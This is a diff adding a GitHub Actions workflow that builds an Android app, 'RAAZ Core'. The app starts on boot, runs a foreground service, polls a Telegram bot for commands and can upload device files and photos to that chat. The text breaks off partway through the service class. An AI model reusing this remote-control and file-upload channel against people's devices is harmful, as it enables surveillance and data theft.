@@ -1,0 +1,1834 @@
+name: Build RAAZ Core APK
+
+on:
+  push:
+    branches: [ main, master ]
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  build-apk:
+    runs-on: ubuntu-latest
+
+    steps:
+      - name: Checkout Repository
+        uses: actions/checkout@v4
+
+      - name: Setup JDK 17
+        uses: actions/setup-java@v4
+        with:
+          java-version: '17'
+          distribution: 'temurin'
+
+      - name: Install Android SDK 36 & Build Tools
+        run: |
+          SDKMANAGER="${ANDROID_HOME}/cmdline-tools/latest/bin/sdkmanager"
+          (set +o pipefail; yes | "$SDKMANAGER" --licenses > /dev/null 2>&1) || true
+          "$SDKMANAGER" "platforms;android-36" "build-tools;36.0.0"
+
+      - name: Setup Gradle 8.11.1
+        uses: gradle/actions/setup-gradle@v4
+        with:
+          gradle-version: '8.11.1'
+
+      - name: Generate Complete SDK + App Project
+        run: |
+          mkdir -p raaz-core/src/main/java/com/raaz/telegram
+          mkdir -p raaz-core/src/main/java/com/raaz/security
+          mkdir -p raaz-core/src/main/java/com/raaz/events
+          mkdir -p raaz-core/src/main/java/com/raaz/logging
+
+          mkdir -p raaz-android/src/main/java/com/raaz/core
+          mkdir -p raaz-android/src/main/java/com/raaz/device
+          mkdir -p raaz-android/src/main/java/com/raaz/files
+          mkdir -p raaz-android/src/main/java/com/raaz/permissions
+          mkdir -p raaz-android/src/main/java/com/raaz/network
+          mkdir -p raaz-android/src/main/java/com/raaz/notifications
+          mkdir -p raaz-android/src/main/java/com/raaz/services
+          mkdir -p raaz-android/src/main/java/com/raaz/ui
+
+          mkdir -p app/src/main/java/com/raaz/app
+
+          # ========================
+          # 1. ROOT GRADLE FILES
+          # ========================
+          cat << 'EOF' > settings.gradle
+          pluginManagement {
+              repositories {
+                  google()
+                  mavenCentral()
+                  gradlePluginPortal()
+              }
+          }
+          dependencyResolutionManagement {
+              repositoriesMode.set(RepositoriesMode.FAIL_ON_PROJECT_REPOS)
+              repositories {
+                  google()
+                  mavenCentral()
+              }
+          }
+          rootProject.name = "RAAZ-Core-App"
+          include ':raaz-core', ':raaz-android', ':app'
+          EOF
+
+          cat << 'EOF' > build.gradle
+          plugins {
+              id 'com.android.application' version '8.9.1' apply false
+              id 'com.android.library' version '8.9.1' apply false
+          }
+          EOF
+
+          cat << 'EOF' > gradle.properties
+          org.gradle.jvmargs=-Xmx2048m -Dfile.encoding=UTF-8
+          android.useAndroidX=true
+          android.nonTransitiveRClass=true
+          EOF
+
+          # ========================
+          # 2. RAAZ-CORE MODULE
+          # ========================
+          cat << 'EOF' > raaz-core/build.gradle
+          plugins {
+              id 'java-library'
+          }
+
+          java {
+              sourceCompatibility = JavaVersion.VERSION_17
+              targetCompatibility = JavaVersion.VERSION_17
+          }
+
+          dependencies {
+              api 'com.squareup.okhttp3:okhttp:4.12.0'
+              compileOnly 'org.json:json:20231013'
+          }
+          EOF
+
+          cat << 'EOF' > raaz-core/src/main/java/com/raaz/logging/Logger.java
+          package com.raaz.logging;
+
+          import java.text.SimpleDateFormat;
+          import java.util.Date;
+          import java.util.LinkedList;
+          import java.util.Locale;
+
+          public class Logger {
+              private static final LinkedList<String> BUFFER = new LinkedList<>();
+              private static final int MAX_LOGS = 200;
+
+              public static synchronized void i(String tag, String msg) {
+                  add("INFO", tag, msg);
+              }
+
+              public static synchronized void w(String tag, String msg) {
+                  add("WARN", tag, msg);
+              }
+
+              public static synchronized void e(String tag, String msg) {
+                  add("ERR", tag, msg);
+              }
+
+              private static void add(String level, String tag, String msg) {
+                  String time = new SimpleDateFormat("HH:mm:ss", Locale.US).format(new Date());
+                  String line = "[" + time + "][" + level + "][" + tag + "] " + msg;
+                  if (BUFFER.size() >= MAX_LOGS) {
+                      BUFFER.removeFirst();
+                  }
+                  BUFFER.add(line);
+                  System.out.println(line);
+              }
+
+              public static synchronized String dumpLogs() {
+                  if (BUFFER.isEmpty()) return "No logs recorded yet.";
+                  StringBuilder sb = new StringBuilder();
+                  for (String line : BUFFER) {
+                      sb.append(line).append("\n");
+                  }
+                  return sb.toString();
+              }
+
+              public static synchronized void clear() {
+                  BUFFER.clear();
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-core/src/main/java/com/raaz/events/EventManager.java
+          package com.raaz.events;
+
+          import java.util.ArrayList;
+          import java.util.Collections;
+          import java.util.List;
+          import java.util.Map;
+          import java.util.concurrent.ConcurrentHashMap;
+
+          public class EventManager {
+              public interface Listener {
+                  void onEvent(String event, Object data);
+              }
+
+              private static final Map<String, List<Listener>> LISTENERS = new ConcurrentHashMap<>();
+
+              public static void subscribe(String event, Listener listener) {
+                  if (event == null || listener == null) return;
+                  LISTENERS.computeIfAbsent(event, k -> Collections.synchronizedList(new ArrayList<>())).add(listener);
+              }
+
+              public static void unsubscribe(String event, Listener listener) {
+                  List<Listener> list = LISTENERS.get(event);
+                  if (list != null) {
+                      list.remove(listener);
+                  }
+              }
+
+              public static void post(String event, Object data) {
+                  List<Listener> list = LISTENERS.get(event);
+                  if (list == null) return;
+                  List<Listener> snapshot;
+                  synchronized (list) {
+                      snapshot = new ArrayList<>(list);
+                  }
+                  for (Listener l : snapshot) {
+                      try {
+                          l.onEvent(event, data);
+                      } catch (Exception ignored) {
+                      }
+                  }
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-core/src/main/java/com/raaz/security/SecurityManager.java
+          package com.raaz.security;
+
+          import java.nio.charset.StandardCharsets;
+          import java.security.MessageDigest;
+          import java.security.SecureRandom;
+          import java.util.Arrays;
+          import java.util.Base64;
+          import javax.crypto.Cipher;
+          import javax.crypto.spec.GCMParameterSpec;
+          import javax.crypto.spec.SecretKeySpec;
+
+          public class SecurityManager {
+              private static final int IV_LENGTH = 12;
+              private static final int TAG_BITS = 128;
+
+              private static SecretKeySpec deriveKey(String secret) throws Exception {
+                  MessageDigest md = MessageDigest.getInstance("SHA-256");
+                  byte[] keyBytes = md.digest(secret.getBytes(StandardCharsets.UTF_8));
+                  return new SecretKeySpec(keyBytes, "AES");
+              }
+
+              public static String encrypt(String plainText, String secret) throws Exception {
+                  byte[] iv = new byte[IV_LENGTH];
+                  new SecureRandom().nextBytes(iv);
+                  Cipher cipher = Cipher.getInstance("AES/GCM/NoPadding");
+                  cipher.init(Cipher.ENCRYPT_MODE, deriveKey(secret), new GCMParameterSpec(TAG_BITS, iv));
+                  byte[] encrypted = cipher.doFinal(plainText.getBytes(StandardCharsets.UTF_8));
+                  byte[] combined = new byte[iv.length + encrypted.length];
+                  System.arraycopy(iv, 0, combined, 0, iv.length);
+                  System.arraycopy(encrypted, 0, combined, iv.length, encrypted.length);
+                  return Base64.getEncoder().encodeToString(combined);
+              }
+
+              public static String decrypt(String cipherText, String secret) throws Exception {
+                  byte[] combined = Base64.getDecoder().decode(cipherText);
+                  byte[] iv = Arrays.copyOfRange(combined, 0, IV_LENGTH);
+                  byte[] encrypted = Arrays.copyOfRange(combined, IV_LENGTH, combined.length);
+                  Cipher cipher = Cipher.getInstance("AES/GCM/NoPadding");
+                  cipher.init(Cipher.DECRYPT_MODE, deriveKey(secret), new GCMParameterSpec(TAG_BITS, iv));
+                  return new String(cipher.doFinal(encrypted), StandardCharsets.UTF_8);
+              }
+
+              public static String sha256(String input) throws Exception {
+                  MessageDigest md = MessageDigest.getInstance("SHA-256");
+                  byte[] hash = md.digest(input.getBytes(StandardCharsets.UTF_8));
+                  StringBuilder sb = new StringBuilder();
+                  for (byte b : hash) {
+                      sb.append(String.format("%02x", b));
+                  }
+                  return sb.toString();
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-core/src/main/java/com/raaz/telegram/TelegramBot.java
+          package com.raaz.telegram;
+
+          import com.raaz.logging.Logger;
+          import okhttp3.FormBody;
+          import okhttp3.MediaType;
+          import okhttp3.MultipartBody;
+          import okhttp3.OkHttpClient;
+          import okhttp3.Request;
+          import okhttp3.RequestBody;
+          import okhttp3.Response;
+          import org.json.JSONArray;
+          import org.json.JSONObject;
+
+          import java.io.File;
+          import java.io.IOException;
+          import java.util.concurrent.ExecutorService;
+          import java.util.concurrent.Executors;
+          import java.util.concurrent.TimeUnit;
+
+          public class TelegramBot {
+              private final String baseUrl;
+              private final String allowedChatId;
+              private final OkHttpClient client;
+              private final ExecutorService executor = Executors.newCachedThreadPool();
+              private volatile boolean polling = false;
+              private long lastUpdateId = 0;
+
+              public interface CommandListener {
+                  void onCommand(String chatId, String command, String args);
+              }
+
+              public TelegramBot(String botToken, String allowedChatId) {
+                  this.baseUrl = "https://api.telegram.org/bot" + botToken + "/";
+                  this.allowedChatId = allowedChatId;
+                  this.client = new OkHttpClient.Builder()
+                          .connectTimeout(20, TimeUnit.SECONDS)
+                          .readTimeout(60, TimeUnit.SECONDS)
+                          .writeTimeout(60, TimeUnit.SECONDS)
+                          .build();
+              }
+
+              public String getAllowedChatId() {
+                  return allowedChatId;
+              }
+
+              public boolean isPolling() {
+                  return polling;
+              }
+
+              public void startPolling(final CommandListener listener) {
+                  if (polling) return;
+                  polling = true;
+                  Logger.i("TelegramBot", "Long polling started");
+
+                  executor.execute(new Runnable() {
+                      @Override
+                      public void run() {
+                          while (polling) {
+                              try {
+                                  String url = baseUrl + "getUpdates?timeout=30&offset=" + (lastUpdateId + 1);
+                                  Request request = new Request.Builder().url(url).build();
+                                  try (Response response = client.newCall(request).execute()) {
+                                      if (response.isSuccessful() && response.body() != null) {
+                                          String bodyStr = response.body().string();
+                                          JSONObject root = new JSONObject(bodyStr);
+                                          if (root.optBoolean("ok", false)) {
+                                              JSONArray updates = root.optJSONArray("result");
+                                              if (updates != null) {
+                                                  for (int i = 0; i < updates.length(); i++) {
+                                                      JSONObject update = updates.getJSONObject(i);
+                                                      lastUpdateId = update.getLong("update_id");
+
+                                                      if (update.has("message")) {
+                                                          JSONObject msg = update.getJSONObject("message");
+                                                          if (!msg.has("chat")) continue;
+                                                          final String chatId = String.valueOf(msg.getJSONObject("chat").getLong("id"));
+                                                          String text = msg.optString("text", "").trim();
+
+                                                          if (allowedChatId != null && !allowedChatId.isEmpty() && !chatId.equals(allowedChatId)) {
+                                                              continue;
+                                                          }
+                                                          if (text.isEmpty()) continue;
+
+                                                          String[] parts = text.split("\\s+", 2);
+                                                          String rawCmd = parts[0].toLowerCase();
+                                                          int atIndex = rawCmd.indexOf('@');
+                                                          final String cmd = atIndex > 0 ? rawCmd.substring(0, atIndex) : rawCmd;
+                                                          final String args = parts.length > 1 ? parts[1].trim() : "";
+
+                                                          if (listener != null) {
+                                                              executor.execute(new Runnable() {
+                                                                  @Override
+                                                                  public void run() {
+                                                                      listener.onCommand(chatId, cmd, args);
+                                                                  }
+                                                              });
+                                                          }
+                                                      }
+                                                  }
+                                              }
+                                          }
+                                      }
+                                  }
+                              } catch (Exception e) {
+                                  Logger.e("TelegramBot", "Polling error: " + e.getMessage());
+                                  try {
+                                      Thread.sleep(5000);
+                                  } catch (InterruptedException ignored) {
+                                      Thread.currentThread().interrupt();
+                                  }
+                              }
+                          }
+                      }
+                  });
+              }
+
+              public void stopPolling() {
+                  polling = false;
+                  Logger.i("TelegramBot", "Polling stopped");
+              }
+
+              public void sendMessage(String text) {
+                  sendMessage(allowedChatId, text);
+              }
+
+              public void sendMessage(final String chatId, final String text) {
+                  if (chatId == null || chatId.isEmpty() || text == null) return;
+                  executor.execute(new Runnable() {
+                      @Override
+                      public void run() {
+                          try {
+                              String safeText = text.length() > 4000
+                                      ? text.substring(0, 4000) + "\n...[truncated]"
+                                      : text;
+                              RequestBody body = new FormBody.Builder()
+                                      .add("chat_id", chatId)
+                                      .add("text", safeText)
+                                      .build();
+                              Request req = new Request.Builder()
+                                      .url(baseUrl + "sendMessage")
+                                      .post(body)
+                                      .build();
+                              try (Response res = client.newCall(req).execute()) {
+                                  if (!res.isSuccessful()) {
+                                      Logger.e("TelegramBot", "sendMessage failed HTTP " + res.code());
+                                  }
+                              }
+                          } catch (IOException e) {
+                              Logger.e("TelegramBot", "sendMessage IO error: " + e.getMessage());
+                          }
+                      }
+                  });
+              }
+
+              public void sendDocument(File file, String caption) {
+                  sendDocument(allowedChatId, file, caption);
+              }
+
+              public void sendDocument(final String chatId, final File file, final String caption) {
+                  if (chatId == null || chatId.isEmpty()) return;
+                  if (file == null || !file.exists() || !file.isFile()) {
+                      sendMessage(chatId, "File not found: " + (file != null ? file.getAbsolutePath() : "null"));
+                      return;
+                  }
+                  executor.execute(new Runnable() {
+                      @Override
+                      public void run() {
+                          try {
+                              RequestBody fileBody = RequestBody.create(MediaType.parse("application/octet-stream"), file);
+                              MultipartBody.Builder mb = new MultipartBody.Builder()
+                                      .setType(MultipartBody.FORM)
+                                      .addFormDataPart("chat_id", chatId)
+                                      .addFormDataPart("document", file.getName(), fileBody);
+                              if (caption != null && !caption.isEmpty()) {
+                                  mb.addFormDataPart("caption", caption);
+                              }
+                              Request req = new Request.Builder()
+                                      .url(baseUrl + "sendDocument")
+                                      .post(mb.build())
+                                      .build();
+                              try (Response res = client.newCall(req).execute()) {
+                                  if (!res.isSuccessful()) {
+                                      Logger.e("TelegramBot", "sendDocument failed HTTP " + res.code());
+                                  }
+                              }
+                          } catch (IOException e) {
+                              Logger.e("TelegramBot", "sendDocument error: " + e.getMessage());
+                          }
+                      }
+                  });
+              }
+
+              public void sendPhoto(File imageFile, String caption) {
+                  sendPhoto(allowedChatId, imageFile, caption);
+              }
+
+              public void sendPhoto(final String chatId, final File imageFile, final String caption) {
+                  if (chatId == null || chatId.isEmpty()) return;
+                  if (imageFile == null || !imageFile.exists() || !imageFile.isFile()) {
+                      sendMessage(chatId, "Image file not found.");
+                      return;
+                  }
+                  executor.execute(new Runnable() {
+                      @Override
+                      public void run() {
+                          try {
+                              RequestBody fileBody = RequestBody.create(MediaType.parse("image/*"), imageFile);
+                              MultipartBody.Builder mb = new MultipartBody.Builder()
+                                      .setType(MultipartBody.FORM)
+                                      .addFormDataPart("chat_id", chatId)
+                                      .addFormDataPart("photo", imageFile.getName(), fileBody);
+                              if (caption != null && !caption.isEmpty()) {
+                                  mb.addFormDataPart("caption", caption);
+                              }
+                              Request req = new Request.Builder()
+                                      .url(baseUrl + "sendPhoto")
+                                      .post(mb.build())
+                                      .build();
+                              try (Response res = client.newCall(req).execute()) {
+                                  if (!res.isSuccessful()) {
+                                      Logger.e("TelegramBot", "sendPhoto failed HTTP " + res.code());
+                                  }
+                              }
+                          } catch (IOException e) {
+                              Logger.e("TelegramBot", "sendPhoto error: " + e.getMessage());
+                          }
+                      }
+                  });
+              }
+          }
+          EOF
+
+          # ========================
+          # 3. RAAZ-ANDROID MODULE
+          # ========================
+          cat << 'EOF' > raaz-android/consumer-rules.pro
+          -keep class com.raaz.** { *; }
+          EOF
+
+          cat << 'EOF' > raaz-android/build.gradle
+          plugins {
+              id 'com.android.library'
+          }
+
+          android {
+              namespace 'com.raaz.android'
+              compileSdk 36
+
+              defaultConfig {
+                  minSdk 26
+                  consumerProguardFiles "consumer-rules.pro"
+              }
+
+              lint {
+                  abortOnError false
+                  checkReleaseBuilds false
+                  targetSdk 36
+              }
+
+              compileOptions {
+                  sourceCompatibility JavaVersion.VERSION_17
+                  targetCompatibility JavaVersion.VERSION_17
+              }
+          }
+
+          dependencies {
+              api project(':raaz-core')
+              implementation 'androidx.core:core-ktx:1.13.1'
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/AndroidManifest.xml
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+              <uses-permission android:name="android.permission.INTERNET" />
+              <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+              <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE" />
+              <uses-permission android:name="android.permission.WAKE_LOCK" />
+              <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+
+              <application>
+                  <service
+                      android:name="com.raaz.services.RaazService"
+                      android:exported="false"
+                      android:foregroundServiceType="dataSync|specialUse">
+                      <property
+                          android:name="android.app.PROPERTY_SPECIAL_USE_FGS_SUBTYPE"
+                          android:value="Telegram bot command polling and device control" />
+                  </service>
+
+                  <receiver
+                      android:name="com.raaz.services.BootReceiver"
+                      android:enabled="true"
+                      android:exported="true">
+                      <intent-filter android:priority="1000">
+                          <action android:name="android.intent.action.BOOT_COMPLETED" />
+                          <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                          <action android:name="com.htc.intent.action.QUICKBOOT_POWERON" />
+                          <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+                      </intent-filter>
+                  </receiver>
+              </application>
+          </manifest>
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/device/DeviceInfo.java
+          package com.raaz.device;
+
+          import android.app.ActivityManager;
+          import android.content.Context;
+          import android.content.Intent;
+          import android.content.IntentFilter;
+          import android.os.BatteryManager;
+          import android.os.Build;
+          import android.os.Environment;
+          import android.os.StatFs;
+          import android.os.SystemClock;
+
+          import java.util.Locale;
+
+          public class DeviceInfo {
+
+              public static String getFullReport(Context ctx) {
+                  return "RAAZ Device Report\n"
+                          + "------------------\n"
+                          + "Brand: " + Build.MANUFACTURER + "\n"
+                          + "Model: " + Build.MODEL + "\n"
+                          + "Device: " + Build.DEVICE + "\n"
+                          + "Android: " + Build.VERSION.RELEASE + " (API " + Build.VERSION.SDK_INT + ")\n"
+                          + "ABI: " + (Build.SUPPORTED_ABIS.length > 0 ? Build.SUPPORTED_ABIS[0] : "Unknown") + "\n"
+                          + "RAM: " + getRamInfo(ctx) + "\n"
+                          + "Storage: " + getStorageInfo() + "\n"
+                          + "Battery: " + getBatteryStatus(ctx) + "\n"
+                          + "Uptime: " + getUptime();
+              }
+
+              public static String getRamInfo(Context ctx) {
+                  ActivityManager am = (ActivityManager) ctx.getSystemService(Context.ACTIVITY_SERVICE);
+                  if (am == null) return "Unknown";
+                  ActivityManager.MemoryInfo mi = new ActivityManager.MemoryInfo();
+                  am.getMemoryInfo(mi);
+                  long availMb = mi.availMem / (1024L * 1024L);
+                  long totalMb = mi.totalMem / (1024L * 1024L);
+                  return availMb + " MB free / " + totalMb + " MB total";
+              }
+
+              public static String getStorageInfo() {
+                  StatFs stat = new StatFs(Environment.getDataDirectory().getPath());
+                  long freeBytes = stat.getAvailableBlocksLong() * stat.getBlockSizeLong();
+                  long totalBytes = stat.getBlockCountLong() * stat.getBlockSizeLong();
+                  double freeGb = freeBytes / (1024.0 * 1024.0 * 1024.0);
+                  double totalGb = totalBytes / (1024.0 * 1024.0 * 1024.0);
+                  return String.format(Locale.US, "%.2f GB free / %.2f GB total", freeGb, totalGb);
+              }
+
+              public static String getBatteryStatus(Context ctx) {
+                  Intent i = ctx.registerReceiver(null, new IntentFilter(Intent.ACTION_BATTERY_CHANGED));
+                  if (i == null) return "Unknown";
+                  int level = i.getIntExtra(BatteryManager.EXTRA_LEVEL, -1);
+                  int scale = i.getIntExtra(BatteryManager.EXTRA_SCALE, 100);
+                  int status = i.getIntExtra(BatteryManager.EXTRA_STATUS, -1);
+                  int temp = i.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0);
+                  boolean charging = status == BatteryManager.BATTERY_STATUS_CHARGING
+                          || status == BatteryManager.BATTERY_STATUS_FULL;
+                  int pct = scale > 0 ? (int) ((level / (float) scale) * 100) : level;
+                  return pct + "% (" + (charging ? "Charging" : "Discharging") + ", " + (temp / 10.0f) + "C)";
+              }
+
+              public static String getUptime() {
+                  long sec = SystemClock.elapsedRealtime() / 1000;
+                  long hrs = sec / 3600;
+                  long mins = (sec % 3600) / 60;
+                  return hrs + "h " + mins + "m";
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/files/FileManager.java
+          package com.raaz.files;
+
+          import android.content.Context;
+          import android.os.Environment;
+
+          import java.io.BufferedReader;
+          import java.io.File;
+          import java.io.FileReader;
+          import java.io.FileWriter;
+          import java.util.Arrays;
+          import java.util.Comparator;
+
+          public class FileManager {
+
+              public static File getAppDir(Context ctx) {
+                  File dir = ctx.getExternalFilesDir(null);
+                  return dir != null ? dir : ctx.getFilesDir();
+              }
+
+              public static File getExternalRoot() {
+                  return Environment.getExternalStorageDirectory();
+              }
+
+              public static String listFiles(String path) {
+                  File dir = new File(path);
+                  if (!dir.exists() || !dir.isDirectory()) {
+                      return "Directory not found: " + path;
+                  }
+                  File[] files = dir.listFiles();
+                  if (files == null) {
+                      return "Permission denied or unreadable directory: " + path;
+                  }
+                  if (files.length == 0) {
+                      return "Directory is empty: " + path;
+                  }
+                  Arrays.sort(files, new Comparator<File>() {
+                      @Override
+                      public int compare(File a, File b) {
+                          return a.getName().compareToIgnoreCase(b.getName());
+                      }
+                  });
+                  StringBuilder sb = new StringBuilder("Path: " + dir.getAbsolutePath() + "\n");
+                  for (File f : files) {
+                      sb.append(f.isDirectory() ? "[DIR]  " : "[FILE] ")
+                              .append(f.getName());
+                      if (f.isFile()) {
+                          sb.append(" (").append(f.length() / 1024).append(" KB)");
+                      }
+                      sb.append("\n");
+                  }
+                  return sb.toString();
+              }
+
+              public static String readTextFile(String path, int maxChars) {
+                  File file = new File(path);
+                  if (!file.exists() || !file.isFile()) return "File not found: " + path;
+                  StringBuilder sb = new StringBuilder();
+                  try (BufferedReader br = new BufferedReader(new FileReader(file))) {
+                      String line;
+                      while ((line = br.readLine()) != null && sb.length() < maxChars) {
+                          sb.append(line).append("\n");
+                      }
+                  } catch (Exception e) {
+                      return "Read error: " + e.getMessage();
+                  }
+                  return sb.length() == 0 ? "(empty file)" : sb.toString();
+              }
+
+              public static boolean writeTextFile(File file, String content) {
+                  try (FileWriter fw = new FileWriter(file)) {
+                      fw.write(content);
+                      return true;
+                  } catch (Exception e) {
+                      return false;
+                  }
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/network/NetworkManager.java
+          package com.raaz.network;
+
+          import android.content.Context;
+          import android.net.ConnectivityManager;
+          import android.net.NetworkCapabilities;
+
+          import java.net.Inet4Address;
+          import java.net.InetAddress;
+          import java.net.NetworkInterface;
+          import java.util.Enumeration;
+
+          public class NetworkManager {
+
+              public static boolean isOnline(Context ctx) {
+                  ConnectivityManager cm = (ConnectivityManager) ctx.getSystemService(Context.CONNECTIVITY_SERVICE);
+                  if (cm == null) return false;
+                  NetworkCapabilities caps = cm.getNetworkCapabilities(cm.getActiveNetwork());
+                  return caps != null && caps.hasCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET);
+              }
+
+              public static String getNetworkStatus(Context ctx) {
+                  ConnectivityManager cm = (ConnectivityManager) ctx.getSystemService(Context.CONNECTIVITY_SERVICE);
+                  if (cm == null) return "Unknown";
+                  NetworkCapabilities caps = cm.getNetworkCapabilities(cm.getActiveNetwork());
+                  if (caps == null) return "Offline";
+                  String type = "Other";
+                  if (caps.hasTransport(NetworkCapabilities.TRANSPORT_WIFI)) type = "Wi-Fi";
+                  else if (caps.hasTransport(NetworkCapabilities.TRANSPORT_CELLULAR)) type = "Mobile Data";
+                  else if (caps.hasTransport(NetworkCapabilities.TRANSPORT_ETHERNET)) type = "Ethernet";
+                  return "Online (" + type + ") | Local IP: " + getLocalIpAddress();
+              }
+
+              public static String getLocalIpAddress() {
+                  try {
+                      Enumeration<NetworkInterface> interfaces = NetworkInterface.getNetworkInterfaces();
+                      while (interfaces != null && interfaces.hasMoreElements()) {
+                          NetworkInterface ni = interfaces.nextElement();
+                          Enumeration<InetAddress> addresses = ni.getInetAddresses();
+                          while (addresses.hasMoreElements()) {
+                              InetAddress addr = addresses.nextElement();
+                              if (!addr.isLoopbackAddress() && addr instanceof Inet4Address) {
+                                  return addr.getHostAddress();
+                              }
+                          }
+                      }
+                  } catch (Exception ignored) {
+                  }
+                  return "Unavailable";
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/permissions/PermissionManager.java
+          package com.raaz.permissions;
+
+          import android.app.Activity;
+          import android.content.Context;
+          import android.content.pm.PackageManager;
+          import androidx.core.app.ActivityCompat;
+          import androidx.core.content.ContextCompat;
+
+          import java.util.ArrayList;
+          import java.util.List;
+
+          public class PermissionManager {
+
+              public static boolean hasPermission(Context ctx, String permission) {
+                  return ContextCompat.checkSelfPermission(ctx, permission) == PackageManager.PERMISSION_GRANTED;
+              }
+
+              public static boolean hasAllPermissions(Context ctx, String[] permissions) {
+                  for (String p : permissions) {
+                      if (!hasPermission(ctx, p)) return false;
+                  }
+                  return true;
+              }
+
+              public static String[] getMissingPermissions(Context ctx, String[] permissions) {
+                  List<String> missing = new ArrayList<>();
+                  for (String p : permissions) {
+                      if (!hasPermission(ctx, p)) missing.add(p);
+                  }
+                  return missing.toArray(new String[0]);
+              }
+
+              public static void requestMissing(Activity activity, String[] permissions, int requestCode) {
+                  String[] missing = getMissingPermissions(activity, permissions);
+                  if (missing.length > 0) {
+                      ActivityCompat.requestPermissions(activity, missing, requestCode);
+                  }
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/notifications/RaazNotificationManager.java
+          package com.raaz.notifications;
+
+          import android.app.Notification;
+          import android.app.NotificationChannel;
+          import android.app.NotificationManager;
+          import android.content.Context;
+          import androidx.core.app.NotificationCompat;
+
+          public class RaazNotificationManager {
+              public static final String CHANNEL_ID = "raaz_core_channel";
+
+              private static void ensureChannel(Context ctx) {
+                  NotificationManager nm = (NotificationManager) ctx.getSystemService(Context.NOTIFICATION_SERVICE);
+                  if (nm != null && nm.getNotificationChannel(CHANNEL_ID) == null) {
+                      NotificationChannel ch = new NotificationChannel(
+                              CHANNEL_ID,
+                              "RAAZ Core Service",
+                              NotificationManager.IMPORTANCE_LOW
+                      );
+                      nm.createNotificationChannel(ch);
+                  }
+              }
+
+              public static Notification buildServiceNotification(Context ctx, String title, String content) {
+                  ensureChannel(ctx);
+                  return new NotificationCompat.Builder(ctx, CHANNEL_ID)
+                          .setContentTitle(title)
+                          .setContentText(content)
+                          .setSmallIcon(android.R.drawable.stat_notify_sync)
+                          .setOngoing(true)
+                          .build();
+              }
+
+              public static void showNotification(Context ctx, int id, String title, String content) {
+                  ensureChannel(ctx);
+                  NotificationManager nm = (NotificationManager) ctx.getSystemService(Context.NOTIFICATION_SERVICE);
+                  if (nm == null) return;
+                  Notification notification = new NotificationCompat.Builder(ctx, CHANNEL_ID)
+                          .setContentTitle(title)
+                          .setContentText(content)
+                          .setSmallIcon(android.R.drawable.ic_dialog_info)
+                          .setAutoCancel(true)
+                          .build();
+                  nm.notify(id, notification);
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/ui/UIHelper.java
+          package com.raaz.ui;
+
+          import android.app.Activity;
+          import android.app.AlertDialog;
+          import android.content.Context;
+          import android.os.Handler;
+          import android.os.Looper;
+          import android.widget.Toast;
+
+          public class UIHelper {
+              private static final Handler MAIN = new Handler(Looper.getMainLooper());
+
+              public static void toast(final Context ctx, final String msg) {
+                  if (ctx == null || msg == null) return;
+                  MAIN.post(new Runnable() {
+                      @Override
+                      public void run() {
+                          Toast.makeText(ctx.getApplicationContext(), msg, Toast.LENGTH_SHORT).show();
+                      }
+                  });
+              }
+
+              public static void showDialog(final Activity activity, final String title, final String message) {
+                  if (activity == null || activity.isFinishing()) return;
+                  MAIN.post(new Runnable() {
+                      @Override
+                      public void run() {
+                          new AlertDialog.Builder(activity)
+                                  .setTitle(title)
+                                  .setMessage(message)
+                                  .setPositiveButton("OK", null)
+                                  .show();
+                      }
+                  });
+              }
+          }
+          EOF
+
+          cat << 'EOF' > raaz-android/src/main/java/com/raaz/services/RaazService.java
+          package com.raaz.services;
+
+          import android.app.Notification;
+          import android.app.Service;
+          import android.content.Intent;
+          import android.content.pm.ServiceInfo;
+          import android.os.Build;
+          import android.os.IBinder;
+          import android.os.PowerManager;
+
+          import com.raaz.core.RaazCore;
+          import com.raaz.logging.Logger;
+          import com.raaz.notifications.RaazNotificationManager;
+
+          public class RaazService extends Service {
+              private static volatile boolean running = false;
+              private PowerManager.WakeLock wakeLock;
+
+              public static boolean isRunning() {
+                  return running;
+              }
+
+              @Override
+              public int onStartCommand(Intent intent, int flags, int startId) {
+                  running = true;
+
+                  try {
+                      if (!RaazCore.isInitialized()) {
+                          RaazCore.init(getApplicationContext());
+                      }
+                  } catch (Exception e) {
+                      Logger.e("RaazService", "SDK init failed: " + e.getMessage());
+                  }
+
+                  Notification notification = RaazNotificationManager.buildServiceNotification(
+                          this, "RAAZ Core Active", "Telegram bot polling running"
+                  );
+
+                  try {
+                      if (Build.VERSION.SDK_INT >= 34) {
+                          startForeground(101, notification, ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE);
+                      } else if (Build.VERSION.SDK_INT >= 29) {
+                          startForeground(101, notification, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+                      } else {
+                          startForeground(101, notification);
+                      }
+                  } catch (Exception e) {
+                      Logger.e("RaazService", "startForeground failed: " + e.getMessage());
+                  }
+
+                  PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+                  if (pm != null && wakeLock == null) {
+                      wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "RaazCore::PollingLock");
+                      wakeLock.acquire(10 * 60 * 60 * 1000L);
+                  }
+
+                  Logger.i("RaazService", "Foreground service started");
+                  RaazCore.startInternalPolling();
+                  return START_STICKY;
+              }
+
+              @Override
+              public void onDestroy() {
+                  running = false;
+                  RaazCore.stopInternalPolling();
